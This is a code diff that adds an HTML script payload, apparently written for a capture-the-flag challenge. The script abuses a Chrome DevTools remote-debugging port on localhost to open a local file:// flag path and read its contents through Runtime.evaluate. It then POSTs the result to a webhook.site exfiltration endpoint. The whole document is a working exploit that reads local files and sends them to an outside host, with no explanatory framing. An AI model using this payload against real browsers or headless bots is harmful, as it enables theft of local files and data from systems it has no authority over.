@@ -1,2 +1,47 @@
 
-const HOOK = "https://webhook.site/...";
+<script>
+const HOOK = "https://webhook.site/YOUR_WEBHOOK_UUID";
+
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+
+async function send(data) {
+  await fetch(HOOK, {
+    method: "POST",
+    mode: "no-cors",
+    body: JSON.stringify(data)
+  });
+}
+
+(async () => {
+  try {
+    const path = "/challenge/flag-53035d3cba0664dfac37ff64b6e0f86e";
+
+    const r = await fetch(
+      "http://localhost:9222/json/new?file://" + path,
+      {method: "PUT"}
+    );
+
+    const target = await r.json();
+    const ws = new WebSocket(target.webSocketDebuggerUrl);
+
+    ws.onopen = async () => {
+      await sleep(500);
+
+      ws.send(JSON.stringify({
+        id: 1,
+        method: "Runtime.evaluate",
+        params: {expression: "document.body.innerHTML"}
+      }));
+    };
+
+    ws.onmessage = e => send({
+      stage: "FLAG",
+      result: e.data
+    });
+
+    ws.onerror = e => send({error: "WebSocket error"});
+  } catch(e) {
+    send({error: String(e)});
+  }
+})();
+</script>
